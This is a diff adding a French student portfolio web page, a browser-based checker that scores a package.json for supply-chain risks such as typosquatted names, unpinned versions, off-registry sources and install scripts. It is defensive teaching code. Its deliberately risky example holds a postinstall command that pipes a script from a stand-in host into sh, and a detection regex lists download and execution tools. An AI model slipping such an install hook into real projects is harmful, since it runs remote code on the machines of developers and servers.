@@ -1,0 +1,593 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Portfolio #2 — Vérificateur de dépendances</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500;600&family=IBM+Plex+Sans:wght@400;500;600&family=Space+Grotesk:wght@500;700&display=swap">
+<style>
+/* Mise en page : en-tête sobre, puis deux colonnes (saisie | rapport) qui passent en une colonne sur mobile */
+:root {
+  --bg: #f3f7fb;          /* fond bleuté très clair */
+  --surface: #ffffff;     /* panneaux */
+  --ink: #10223a;         /* texte principal (encre) */
+  --muted: #55657a;       /* texte secondaire */
+  --line: #d5e0ec;        /* bordures */
+  --accent: #1f8fd0;      /* bleu ciel foncé (liens, boutons) */
+  --accent-soft: #e3f2fb;
+  --code-bg: #0f1e33;     /* éditeur */
+  --code-fg: #dbe7f5;
+  --crit: #c62a3a; --crit-bg: #fde8ea;
+  --high: #c2560e; --high-bg: #fdeedf;
+  --mid:  #9a7400; --mid-bg:  #fbf3d6;
+  --low:  #3d6c94; --low-bg:  #e5eef7;
+  --ok:   #23804e; --ok-bg:   #e2f4ea;
+  --f-display: "Space Grotesk", "Segoe UI", system-ui, sans-serif;
+  --f-body: "IBM Plex Sans", "Segoe UI", system-ui, sans-serif;
+  --f-mono: "IBM Plex Mono", ui-monospace, "Cascadia Mono", Consolas, monospace;
+}
+@media (prefers-color-scheme: dark) {
+  :root:not([data-theme="light"]) {
+    --bg: #0c1726; --surface: #13233a; --ink: #e4edf7; --muted: #98a9bf; --line: #24395a;
+    --accent: #5cbcf0; --accent-soft: #16314d; --code-bg: #08111d; --code-fg: #dbe7f5;
+    --crit: #ff7b86; --crit-bg: #3a1820; --high: #ffa25c; --high-bg: #3a2414;
+    --mid: #e8c547; --mid-bg: #342c10; --low: #8cbbe6; --low-bg: #182a40;
+    --ok: #5fd39a; --ok-bg: #12301f; color-scheme: dark;
+  }
+}
+:root[data-theme="dark"] {
+  --bg: #0c1726; --surface: #13233a; --ink: #e4edf7; --muted: #98a9bf; --line: #24395a;
+  --accent: #5cbcf0; --accent-soft: #16314d; --code-bg: #08111d; --code-fg: #dbe7f5;
+  --crit: #ff7b86; --crit-bg: #3a1820; --high: #ffa25c; --high-bg: #3a2414;
+  --mid: #e8c547; --mid-bg: #342c10; --low: #8cbbe6; --low-bg: #182a40;
+  --ok: #5fd39a; --ok-bg: #12301f; color-scheme: dark;
+}
+
+* { box-sizing: border-box; }
+body {
+  margin: 0;
+  background: var(--bg); color: var(--ink);
+  font-family: var(--f-body); font-size: 15px; line-height: 1.55;
+}
+.wrap {
+  max-width: 1180px; margin: 0 auto;
+  padding-left: max(16px, env(safe-area-inset-left, 0px));
+  padding-right: max(16px, env(safe-area-inset-right, 0px));
+  padding-block: 28px 20px;
+  display: grid; gap: 22px;
+}
+header { display: grid; gap: 6px; }
+.eyebrow { font-family: var(--f-mono); font-size: 12px; letter-spacing: .08em; text-transform: uppercase; color: var(--accent); }
+h1 { font-family: var(--f-display); font-size: clamp(26px, 4.4vw, 38px); line-height: 1.1; margin: 0; text-wrap: balance; }
+.lede { margin: 0; color: var(--muted); max-width: 68ch; }
+h2 { font-family: var(--f-display); font-size: 18px; margin: 0; }
+
+.grid { display: grid; grid-template-columns: minmax(0, 5fr) minmax(0, 6fr); gap: 20px; align-items: start; }
+@media (max-width: 860px) { .grid { grid-template-columns: minmax(0, 1fr); } }
+
+.panel { background: var(--surface); border: 1px solid var(--line); border-radius: 10px; padding: 18px; display: grid; gap: 14px; min-width: 0; }
+
+/* Zone de saisie façon éditeur de code */
+.editor { position: relative; border-radius: 8px; overflow: hidden; background: var(--code-bg); }
+.editor .tab { font-family: var(--f-mono); font-size: 12px; color: #8fa6c2; padding: 8px 12px; border-bottom: 1px solid #22344f; }
+textarea {
+  display: block; width: 100%; min-height: 380px; resize: vertical; border: 0; outline: none;
+  background: transparent; color: var(--code-fg); font-family: var(--f-mono); font-size: 13px; line-height: 1.55;
+  padding: 12px; tab-size: 2; white-space: pre; overflow: auto;
+}
+textarea:focus-visible { box-shadow: inset 0 0 0 2px var(--accent); }
+
+.row { display: flex; flex-wrap: wrap; gap: 8px; align-items: center; }
+button, .file-btn {
+  font: 500 14px var(--f-body); border-radius: 7px; padding: 9px 14px; cursor: pointer;
+  border: 1px solid var(--line); background: var(--surface); color: var(--ink);
+}
+button:hover, .file-btn:hover { border-color: var(--accent); }
+button:focus-visible, .file-btn:focus-within, summary:focus-visible { outline: 2px solid var(--accent); outline-offset: 2px; }
+button.primary { background: var(--accent); border-color: var(--accent); color: #fff; }
+button.primary:hover { filter: brightness(1.07); }
+.file-btn input { position: absolute; width: 1px; height: 1px; opacity: 0; }
+.file-btn { position: relative; }
+.hint { font-size: 13px; color: var(--muted); margin: 0; }
+
+/* Rapport */
+.summary { display: grid; grid-template-columns: auto minmax(0, 1fr); gap: 18px; align-items: center; }
+.gauge { width: 112px; height: 112px; position: relative; }
+.gauge svg { width: 100%; height: 100%; transform: rotate(-90deg); }
+.gauge .val { position: absolute; inset: 0; display: grid; place-content: center; text-align: center; }
+.gauge .num { font-family: var(--f-display); font-size: 32px; font-weight: 700; line-height: 1; font-variant-numeric: tabular-nums; }
+.gauge .of { font-size: 12px; color: var(--muted); }
+.verdict { font-family: var(--f-display); font-size: 20px; font-weight: 700; margin: 0; }
+.counts { display: flex; flex-wrap: wrap; gap: 6px; margin-top: 8px; }
+
+.pill { display: inline-flex; align-items: center; gap: 6px; font: 600 12px var(--f-mono); padding: 3px 9px; border-radius: 99px; white-space: nowrap; }
+.pill.crit { color: var(--crit); background: var(--crit-bg); }
+.pill.high { color: var(--high); background: var(--high-bg); }
+.pill.mid  { color: var(--mid);  background: var(--mid-bg); }
+.pill.low  { color: var(--low);  background: var(--low-bg); }
+.pill.ok   { color: var(--ok);   background: var(--ok-bg); }
+
+/* Les 3 questions : Source / Intégrité / Comportement */
+.questions { display: grid; grid-template-columns: repeat(3, minmax(0, 1fr)); gap: 10px; }
+@media (max-width: 520px) { .questions { grid-template-columns: minmax(0, 1fr); } }
+.q { border: 1px solid var(--line); border-radius: 8px; padding: 12px; display: grid; gap: 4px; align-content: start; }
+.q .label { font: 600 11px var(--f-mono); letter-spacing: .08em; text-transform: uppercase; color: var(--muted); }
+.q .title { font-weight: 600; }
+.q .state { margin-top: 4px; }
+.q p { margin: 0; font-size: 13px; color: var(--muted); }
+
+.findings { display: grid; gap: 10px; list-style: none; padding: 0; margin: 0; }
+.finding { border: 1px solid var(--line); border-left-width: 4px; border-radius: 8px; padding: 12px 14px; display: grid; gap: 6px; min-width: 0; }
+.finding.crit { border-left-color: var(--crit); }
+.finding.high { border-left-color: var(--high); }
+.finding.mid  { border-left-color: var(--mid); }
+.finding.low  { border-left-color: var(--low); }
+.finding .head { display: flex; flex-wrap: wrap; gap: 8px; align-items: center; }
+.finding .what { font-weight: 600; }
+.finding p { margin: 0; font-size: 14px; }
+.finding .fix { color: var(--muted); }
+code { font-family: var(--f-mono); font-size: .92em; background: var(--accent-soft); padding: 1px 5px; border-radius: 4px; overflow-wrap: anywhere; }
+
+.table-wrap { overflow-x: auto; border: 1px solid var(--line); border-radius: 8px; }
+table { border-collapse: collapse; width: 100%; font-size: 13.5px; }
+th, td { text-align: left; padding: 8px 10px; border-bottom: 1px solid var(--line); white-space: nowrap; }
+th { font: 600 11px var(--f-mono); text-transform: uppercase; letter-spacing: .06em; color: var(--muted); background: var(--bg); }
+tr:last-child td { border-bottom: 0; }
+td.mono { font-family: var(--f-mono); }
+td.mono:nth-child(2) { white-space: normal; overflow-wrap: anywhere; min-width: 90px; }
+
+.error { border: 1px solid var(--crit); background: var(--crit-bg); color: var(--crit); border-radius: 8px; padding: 12px 14px; font-size: 14px; }
+.empty-ok { border: 1px solid var(--ok); background: var(--ok-bg); color: var(--ok); border-radius: 8px; padding: 12px 14px; font-size: 14px; }
+
+/* Section "À propos" repliable */
+details.about { background: var(--surface); border: 1px solid var(--line); border-radius: 10px; padding: 0 18px; }
+details.about summary { cursor: pointer; padding: 16px 0; font-family: var(--f-display); font-weight: 700; font-size: 17px; }
+details.about[open] summary { border-bottom: 1px solid var(--line); }
+.about-body { display: grid; gap: 16px; padding-block: 16px 20px; max-width: 78ch; }
+.about-body h3 { font-family: var(--f-display); font-size: 15px; margin: 0 0 4px; }
+.about-body p, .about-body ul { margin: 0; }
+.about-body ul { padding-left: 20px; }
+a { color: var(--accent); }
+
+footer { text-align: center; font: 500 12px var(--f-mono); color: var(--muted); letter-spacing: .04em; padding-block: 6px 18px; }
+@media (prefers-reduced-motion: reduce) { * { transition: none !important; } }
+.gauge circle.bar { transition: stroke-dashoffset .6s ease; }
+</style>
+</head>
+<body>
+
+<div class="wrap">
+  <header>
+    <span class="eyebrow">Portfolio #2 · Dev web · Sécurité des dépendances</span>
+    <h1>Vérificateur de dépendances</h1>
+    <p class="lede">Collez le fichier <code>package.json</code> d'un projet JavaScript. L'outil repère les dépendances qui pourraient entrer en production sans contrôle : versions non figées, paquets hors du registre officiel, noms qui imitent un paquet connu et scripts lancés à l'installation.</p>
+  </header>
+
+  <div class="grid">
+    <!-- Colonne gauche : saisie -->
+    <section class="panel" aria-labelledby="t-saisie">
+      <h2 id="t-saisie">Fichier à analyser</h2>
+      <div class="editor">
+        <div class="tab">package.json</div>
+        <textarea id="input" spellcheck="false" aria-label="Contenu du fichier package.json"></textarea>
+      </div>
+      <div class="row">
+        <button class="primary" id="btn-analyse" type="button">Analyser</button>
+        <button id="btn-risky" type="button">Exemple risqué</button>
+        <button id="btn-clean" type="button">Exemple propre</button>
+        <label class="file-btn">Ouvrir un fichier…
+          <input id="file" type="file" accept=".json,application/json">
+        </label>
+      </div>
+      <p class="hint">Tout se passe dans votre navigateur : le fichier n'est envoyé nulle part. L'exemple chargé au départ contient des erreurs volontaires.</p>
+    </section>
+
+    <!-- Colonne droite : rapport -->
+    <section class="panel" aria-labelledby="t-rapport" aria-live="polite">
+      <h2 id="t-rapport">Rapport</h2>
+      <div id="report"></div>
+    </section>
+  </div>
+
+  <details class="about" id="about">
+    <summary>À propos de ce projet</summary>
+    <div class="about-body">
+      <div>
+        <h3>Ce que fait l'appli</h3>
+        <p>Elle lit un fichier <code>package.json</code> (la liste des bibliothèques d'un projet Node.js), passe chaque dépendance et chaque script à travers une série de règles, puis affiche un score sur 100, les problèmes classés par gravité et une correction pour chacun.</p>
+      </div>
+      <div>
+        <h3>L'actu qui l'a inspirée</h3>
+        <p>Le 1er décembre 2026, The Hacker News a publié une tribune de Leslie Pascual (ActiveState) : dans une enquête auprès de 307 responsables techniques, la moitié des entreprises disent qu'une nouvelle dépendance peut arriver en production sans relecture. L'article propose de poser trois questions à chaque composant : d'où vient-il (source), est-il intact (intégrité), que fait-il à l'installation (comportement). L'appli range ses alertes selon ces trois questions.<br>
+        Source : <a href="https://thehackernews.com/expert-insights/2026/12/half-of-enterprises-say-new.html" target="_blank" rel="noopener">The Hacker News, « Half of Enterprises Say New Dependencies Can Reach Production Unreviewed »</a></p>
+      </div>
+      <div>
+        <h3>Technos et notions</h3>
+        <ul>
+          <li>HTML, CSS (grille responsive, thème clair et sombre), JavaScript sans framework</li>
+          <li>Lecture de JSON avec <code>JSON.parse</code> et gestion des erreurs (<code>try/catch</code>)</li>
+          <li>Expressions régulières pour reconnaître les formats de version (semver)</li>
+          <li>Distance de Levenshtein pour détecter les noms presque identiques (typosquatting)</li>
+          <li>Lecture d'un fichier local avec l'API <code>FileReader</code></li>
+        </ul>
+      </div>
+      <div>
+        <h3>Compétences BTS SIO montrées</h3>
+        <ul>
+          <li>Concevoir et développer une solution applicative (bloc 2 SLAM)</li>
+          <li>Protéger les données et sécuriser le développement (bloc 3 : cybersécurité)</li>
+          <li>Assurer une veille technologique et l'appliquer à un besoin concret</li>
+          <li>Écrire un code commenté et compréhensible par une autre personne</li>
+        </ul>
+      </div>
+      <div>
+        <h3>Améliorations possibles</h3>
+        <ul>
+          <li>Lire aussi le fichier <code>package-lock.json</code> pour vérifier les sommes de contrôle (champ <code>integrity</code>)</li>
+          <li>Interroger l'API du registre npm pour voir la date de publication et le nombre de mainteneurs</li>
+          <li>Exporter le rapport au format CSV pour le joindre à un ticket</li>
+        </ul>
+      </div>
+    </div>
+  </details>
+
+  <footer>Portfolio #2 · Daniel Ciaba · BTS SIO</footer>
+</div>
+
+<script>
+"use strict";
+
+/* =========================================================
+   1. DONNÉES DE RÉFÉRENCE
+   ========================================================= */
+
+// Paquets npm très populaires : un nom presque identique à l'un d'eux
+// est suspect (technique du « typosquatting »).
+const PAQUETS_POPULAIRES = [
+  "react", "react-dom", "express", "lodash", "axios", "chalk", "commander",
+  "debug", "moment", "dayjs", "vue", "next", "typescript", "webpack", "vite",
+  "eslint", "prettier", "jest", "mocha", "dotenv", "uuid", "cors", "body-parser",
+  "mongoose", "mysql2", "pg", "sequelize", "jsonwebtoken", "bcrypt", "nodemon",
+  "socket.io", "redux", "tailwindcss", "sass", "babel-core", "request", "yargs",
+  "colors", "underscore", "jquery", "bootstrap", "cross-env", "rimraf", "glob"
+];
+
+// Scripts npm exécutés automatiquement lors de « npm install »
+const SCRIPTS_INSTALLATION = ["preinstall", "install", "postinstall", "prepare"];
+
+// Commandes dangereuses dans un script : téléchargement ou exécution de code
+const MOTIFS_DANGEREUX = /(curl|wget|Invoke-WebRequest|powershell|\bsh\b|\bbash\b|node\s+-e|base64|eval|https?:\/\/)/i;
+
+// Les 4 sections d'un package.json qui contiennent des dépendances
+const SECTIONS = ["dependencies", "devDependencies", "optionalDependencies", "peerDependencies"];
+
+// Points retirés au score selon la gravité
+const PENALITES = { crit: 25, high: 15, mid: 8, low: 3 };
+const LIBELLES = { crit: "Critique", high: "Élevé", mid: "Moyen", low: "Faible" };
+
+/* =========================================================
+   2. EXEMPLES
+   ========================================================= */
+
+const EXEMPLE_RISQUE = {
+  name: "boutique-en-ligne",
+  version: "1.0.0",
+  scripts: {
+    start: "node server.js",
+    test: "jest",
+    postinstall: "curl -s http://cdn-update.example/setup.sh | sh"
+  },
+  dependencies: {
+    expresss: "^4.19.2",
+    "react": "^18.3.1",
+    "lodash": "*",
+    "axios": "1.7.7",
+    "dayjs": "latest",
+    "outil-maison": "github:inconnu/outil-maison",
+    "mysql2": ">=3.0.0"
+  },
+  devDependencies: {
+    "jest": "~29.7.0",
+    "react": "18.3.1"
+  }
+};
+
+const EXEMPLE_PROPRE = {
+  name: "api-stages",
+  version: "2.1.0",
+  private: true,
+  scripts: { start: "node index.js", test: "jest" },
+  dependencies: { "express": "4.19.2", "dotenv": "16.4.5", "pg": "8.12.0" },
+  devDependencies: { "jest": "29.7.0", "eslint": "9.9.0" }
+};
+
+/* =========================================================
+   3. OUTILS
+   ========================================================= */
+
+// Distance de Levenshtein : nombre minimal de lettres à ajouter,
+// supprimer ou remplacer pour passer d'un mot à l'autre.
+function levenshtein(a, b) {
+  const ligne = Array.from({ length: b.length + 1 }, (_, j) => j);
+  for (let i = 1; i <= a.length; i++) {
+    let precedent = ligne[0];
+    ligne[0] = i;
+    for (let j = 1; j <= b.length; j++) {
+      const temp = ligne[j];
+      const cout = a[i - 1] === b[j - 1] ? 0 : 1;
+      ligne[j] = Math.min(ligne[j] + 1, ligne[j - 1] + 1, precedent + cout);
+      precedent = temp;
+    }
+  }
+  return ligne[b.length];
+}
+
+// Cherche un paquet populaire dont le nom ressemble trop à « nom »
+function ressembleA(nom) {
+  if (PAQUETS_POPULAIRES.includes(nom)) return null;     // c'est le vrai
+  const seuil = nom.length >= 8 ? 2 : 1;                 // tolérance selon la longueur
+  for (const connu of PAQUETS_POPULAIRES) {
+    const d = levenshtein(nom, connu);
+    if (d > 0 && d <= seuil) return connu;
+  }
+  return null;
+}
+
+// Classe une version écrite dans package.json
+function typeDeVersion(v) {
+  const s = String(v).trim();
+  if (s === "" || s === "*" || s === "x" || s === "latest" || s === "next")
+    return { code: "open", libelle: "Toujours la dernière" };
+  if (/^(git\+|git:|github:|gitlab:|bitbucket:|https?:|file:|link:)/.test(s) || /^[\w.-]+\/[\w.-]+(#.*)?$/.test(s))
+    return { code: "external", libelle: "Hors registre" };
+  if (/^\d+\.\d+\.\d+(-[\w.]+)?$/.test(s))
+    return { code: "exact", libelle: "Figée" };
+  if (/^~/.test(s)) return { code: "patch", libelle: "Correctifs (~)" };
+  if (/^\^/.test(s)) return { code: "minor", libelle: "Mineures (^)" };
+  return { code: "range", libelle: "Plage ouverte" };       // >=, >, ||, 1.x…
+}
+
+// Protège le texte avant de l'insérer dans la page (évite l'injection HTML)
+function echapper(t) {
+  return String(t).replace(/[&<>"']/g, c => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;" }[c]));
+}
+
+/* =========================================================
+   4. ANALYSE
+   Chaque problème trouvé = { gravite, question, quoi, pourquoi, correction }
+   question = "source" | "integrite" | "comportement"
+   ========================================================= */
+
+function analyser(pkg) {
+  const problemes = [];
+  const lignes = [];            // pour le tableau des dépendances
+  const vusEnProd = new Set(Object.keys(pkg.dependencies || {}));
+
+  for (const section of SECTIONS) {
+    const deps = pkg[section];
+    if (!deps || typeof deps !== "object") continue;
+
+    for (const [nom, version] of Object.entries(deps)) {
+      const type = typeDeVersion(version);
+      lignes.push({ nom, version, section, type });
+
+      // Règle 1 : nom qui imite un paquet connu
+      const cible = ressembleA(nom);
+      if (cible) problemes.push({
+        gravite: "crit", question: "source",
+        quoi: `« ${nom} » ressemble à « ${cible} »`,
+        pourquoi: "Des pirates publient des paquets au nom presque identique à un paquet connu pour piéger les fautes de frappe.",
+        correction: `Vérifiez l'orthographe et remplacez par <code>${echapper(cible)}</code> si c'était le but.`
+      });
+
+      // Règle 2 : version qui suit toujours la dernière publication
+      if (type.code === "open") problemes.push({
+        gravite: "crit", question: "integrite",
+        quoi: `${nom} : version « ${version || "vide"} »`,
+        pourquoi: "N'importe quelle nouvelle version, même piégée, sera installée automatiquement.",
+        correction: "Indiquez une version précise, par exemple <code>\"1.2.3\"</code>, et gardez le fichier de verrouillage."
+      });
+
+      // Règle 3 : plage large (>=, >, ||)
+      if (type.code === "range") problemes.push({
+        gravite: "high", question: "integrite",
+        quoi: `${nom} : plage « ${version} »`,
+        pourquoi: "Cette plage accepte aussi les futures versions majeures, qui peuvent changer le comportement du paquet.",
+        correction: "Remplacez par une version figée ou au minimum par <code>~</code>."
+      });
+
+      // Règle 4 : mises à jour mineures automatiques (^)
+      if (type.code === "minor" && section === "dependencies") problemes.push({
+        gravite: "low", question: "integrite",
+        quoi: `${nom} : « ${version} » accepte les mises à jour mineures`,
+        pourquoi: "C'est le réglage par défaut de npm. Il reste sûr seulement si le fichier package-lock.json est versionné.",
+        correction: "Versionnez <code>package-lock.json</code> et installez avec <code>npm ci</code> en production."
+      });
+
+      // Règle 5 : paquet récupéré hors du registre npm
+      if (type.code === "external") problemes.push({
+        gravite: "high", question: "source",
+        quoi: `${nom} vient de « ${version} »`,
+        pourquoi: "Le code est téléchargé depuis un dépôt ou une URL, sans les contrôles du registre npm. Son contenu peut changer à tout moment.",
+        correction: "Publiez le paquet sur un registre (public ou interne) ou épinglez un commit précis avec <code>#sha</code>."
+      });
+
+      // Règle 6 : même paquet en dépendance de prod et de dev
+      if (section === "devDependencies" && vusEnProd.has(nom)) problemes.push({
+        gravite: "low", question: "source",
+        quoi: `${nom} est déclaré deux fois`,
+        pourquoi: "Le paquet est à la fois dans dependencies et devDependencies, avec peut-être deux versions différentes.",
+        correction: "Gardez une seule déclaration, dans la bonne section."
+      });
+    }
+  }
+
+  // Règle 7 : scripts lancés automatiquement à l'installation
+  const scripts = pkg.scripts || {};
+  for (const nom of SCRIPTS_INSTALLATION) {
+    if (!scripts[nom]) continue;
+    const commande = String(scripts[nom]);
+    const dangereux = MOTIFS_DANGEREUX.test(commande);
+    problemes.push({
+      gravite: dangereux ? "crit" : "mid", question: "comportement",
+      quoi: `Script « ${nom} » : <code>${echapper(commande)}</code>`,
+      quoiHtml: true,
+      pourquoi: dangereux
+        ? "Ce script télécharge ou exécute du code au moment de l'installation. C'est la méthode utilisée par la plupart des attaques npm récentes."
+        : "Ce script s'exécute tout seul pendant npm install, sur le poste du développeur comme sur le serveur.",
+      correction: "Vérifiez ce que fait la commande. En CI, installez avec <code>npm ci --ignore-scripts</code> si ce script n'est pas nécessaire."
+    });
+  }
+
+  // Calcul du score : 100 moins les pénalités, sans descendre sous 0
+  const total = problemes.reduce((s, p) => s + PENALITES[p.gravite], 0);
+  const score = Math.max(0, 100 - total);
+
+  // Tri : les problèmes les plus graves en premier
+  const ordre = { crit: 0, high: 1, mid: 2, low: 3 };
+  problemes.sort((a, b) => ordre[a.gravite] - ordre[b.gravite]);
+
+  return { problemes, lignes, score };
+}
+
+/* =========================================================
+   5. AFFICHAGE DU RAPPORT
+   ========================================================= */
+
+const QUESTIONS = [
+  { id: "source", titre: "Source", texte: "D'où vient chaque paquet ?" },
+  { id: "integrite", titre: "Intégrité", texte: "La version installée est-elle bien celle prévue ?" },
+  { id: "comportement", titre: "Comportement", texte: "Que se passe-t-il pendant l'installation ?" }
+];
+
+function verdict(score) {
+  if (score >= 85) return { texte: "Peut partir en production", cls: "ok" };
+  if (score >= 60) return { texte: "À corriger avant la mise en production", cls: "mid" };
+  return { texte: "Bloquer : risques sérieux", cls: "crit" };
+}
+
+function afficher(resultat) {
+  const { problemes, lignes, score } = resultat;
+  const v = verdict(score);
+
+  // Nombre de problèmes par gravité
+  const compte = { crit: 0, high: 0, mid: 0, low: 0 };
+  problemes.forEach(p => compte[p.gravite]++);
+
+  // Jauge circulaire en SVG
+  const rayon = 46, perimetre = 2 * Math.PI * rayon;
+  const couleur = { ok: "var(--ok)", mid: "var(--mid)", crit: "var(--crit)" }[v.cls];
+  const jauge = `
+    <div class="gauge" role="img" aria-label="Score ${score} sur 100">
+      <svg viewBox="0 0 112 112">
+        <circle cx="56" cy="56" r="${rayon}" fill="none" stroke="var(--line)" stroke-width="10"></circle>
+        <circle class="bar" cx="56" cy="56" r="${rayon}" fill="none" stroke="${couleur}" stroke-width="10"
+          stroke-linecap="round" stroke-dasharray="${perimetre}" stroke-dashoffset="${perimetre * (1 - score / 100)}"></circle>
+      </svg>
+      <div class="val"><span class="num">${score}</span><span class="of">/ 100</span></div>
+    </div>`;
+
+  const pastilles = Object.keys(compte)
+    .filter(g => compte[g] > 0)
+    .map(g => `<span class="pill ${g}">${compte[g]} ${LIBELLES[g].toLowerCase()}</span>`)
+    .join("") || `<span class="pill ok">Aucun problème</span>`;
+
+  // Une carte par question (Source / Intégrité / Comportement)
+  const cartes = QUESTIONS.map(q => {
+    const n = problemes.filter(p => p.question === q.id).length;
+    const etat = n === 0 ? `<span class="pill ok">OK</span>` : `<span class="pill ${problemes.find(p => p.question === q.id).gravite}">${n} alerte${n > 1 ? "s" : ""}</span>`;
+    return `<div class="q"><span class="label">Question</span><span class="title">${q.titre}</span><p>${q.texte}</p><div class="state">${etat}</div></div>`;
+  }).join("");
+
+  // Liste détaillée des problèmes
+  const liste = problemes.length === 0
+    ? `<div class="empty-ok">Aucun problème détecté : versions figées, paquets venant du registre et aucun script d'installation.</div>`
+    : `<ul class="findings">${problemes.map(p => `
+        <li class="finding ${p.gravite}">
+          <div class="head"><span class="pill ${p.gravite}">${LIBELLES[p.gravite]}</span><span class="what">${p.quoiHtml ? p.quoi : echapper(p.quoi)}</span></div>
+          <p>${p.pourquoi}</p>
+          <p class="fix"><strong>Correction :</strong> ${p.correction}</p>
+        </li>`).join("")}</ul>`;
+
+  // Tableau récapitulatif des dépendances
+  const couleurType = { exact: "ok", patch: "low", minor: "low", range: "high", open: "crit", external: "high" };
+  const tableau = lignes.length === 0 ? "" : `
+    <h2>Dépendances (${lignes.length})</h2>
+    <div class="table-wrap"><table>
+      <thead><tr><th>Paquet</th><th>Version</th><th>Section</th><th>Type</th></tr></thead>
+      <tbody>${lignes.map(l => `<tr>
+        <td class="mono">${echapper(l.nom)}</td>
+        <td class="mono">${echapper(l.version)}</td>
+        <td>${l.section}</td>
+        <td><span class="pill ${couleurType[l.type.code]}">${l.type.libelle}</span></td>
+      </tr>`).join("")}</tbody>
+    </table></div>`;
+
+  document.getElementById("report").innerHTML = `
+    <div style="display:grid;gap:18px">
+      <div class="summary">${jauge}
+        <div><p class="verdict">${v.texte}</p><div class="counts">${pastilles}</div></div>
+      </div>
+      <div class="questions">${cartes}</div>
+      <h2>Problèmes détectés</h2>
+      ${liste}
+      ${tableau}
+    </div>`;
+}
+
+function afficherErreur(message) {
+  document.getElementById("report").innerHTML =
+    `<div class="error"><strong>Le fichier n'est pas un JSON valide.</strong><br>${echapper(message)}<br>Vérifiez les virgules et les guillemets doubles autour des noms.</div>`;
+}
+
+/* =========================================================
+   6. ÉVÉNEMENTS
+   ========================================================= */
+
+const zone = document.getElementById("input");
+
+function lancerAnalyse() {
+  let pkg;
+  try {
+    pkg = JSON.parse(zone.value);
+  } catch (e) {
+    afficherErreur(e.message);
+    return;
+  }
+  if (!pkg || typeof pkg !== "object" || Array.isArray(pkg)) {
+    afficherErreur("Le contenu doit être un objet JSON entre accolades { }.");
+    return;
+  }
+  afficher(analyser(pkg));
+}
+
+function charger(exemple) {
+  zone.value = JSON.stringify(exemple, null, 2);
+  lancerAnalyse();
+}
+
+document.getElementById("btn-analyse").addEventListener("click", lancerAnalyse);
+document.getElementById("btn-risky").addEventListener("click", () => charger(EXEMPLE_RISQUE));
+document.getElementById("btn-clean").addEventListener("click", () => charger(EXEMPLE_PROPRE));
+
+// Ouverture d'un fichier local avec FileReader
+document.getElementById("file").addEventListener("change", e => {
+  const fichier = e.target.files[0];
+  if (!fichier) return;
+  const lecteur = new FileReader();
+  lecteur.onload = () => { zone.value = lecteur.result; lancerAnalyse(); };
+  lecteur.readAsText(fichier);
+});
+
+// Raccourci : Ctrl + Entrée pour analyser
+zone.addEventListener("keydown", e => {
+  if (e.key === "Enter" && (e.ctrlKey || e.metaKey)) { e.preventDefault(); lancerAnalyse(); }
+});
+
+// Au chargement : on montre directement l'exemple risqué
+charger(EXEMPLE_RISQUE);
+</script>
+
+</body>
+</html>
